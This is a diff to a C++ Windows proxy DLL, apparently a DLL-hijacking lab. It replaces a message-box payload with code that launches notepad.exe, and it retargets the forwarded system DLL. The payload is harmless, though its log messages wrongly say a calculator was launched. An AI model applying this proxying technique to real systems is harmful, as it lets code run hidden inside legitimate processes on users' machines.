@@ -1,4 +1,5 @@
 #include <windows.h>
+                #include <iostream>
 
 extern "C" FARPROC proxy_fns[3];
 
@@ -12,7 +13,36 @@ static const char kPayloadMutexName[] = "Local\\AutoCOM_ProxyPayload_Once";
 
 DWORD WINAPI LabThread(LPVOID)
 {
-    MessageBoxA(NULL, "Proxy DLL loaded successfully", "Proxy Lab", MB_OK);
+    // Initialize startup and process information structures
+    STARTUPINFOW si = { sizeof(si) };
+    PROCESS_INFORMATION pi;
+
+    LPCWSTR appName = L"C:\\Windows\\System32\\notepad.exe";
+
+    // Attempt to create the process
+    bool success = CreateProcessW(
+        appName,      // Application name
+        NULL,         // Command line arguments
+        NULL,         // Process handle not inheritable
+        NULL,         // Thread handle not inheritable
+        FALSE,        // Set handle inheritance to FALSE
+        0,            // No creation flags
+        NULL,         // Use parent's environment block
+        NULL,         // Use parent's starting directory 
+        &si,          // Pointer to STARTUPINFO
+        &pi           // Pointer to PROCESS_INFORMATION
+    );
+
+    if (success) {
+        std::cout << "Calculator launched successfully." << std::endl;
+        
+        // IMPORTANT: Close the handles if you don't need to track the process.
+        // Failing to do this causes a resource leak in your application.
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    } else {
+        std::cerr << "Failed to launch calculator. Error: " << GetLastError() << std::endl;
+    }
     return 0;
 }
 
@@ -40,7 +70,7 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved)
     {
         DisableThreadLibraryCalls(hModule);
 
-        realDll = LoadLibraryA("C:\\Windows\\System32\\LogonController.dll");
+        realDll = LoadLibraryA("C:\\Windows\\system32\\desktopshellext.dll");
 
         if (!realDll)
         {
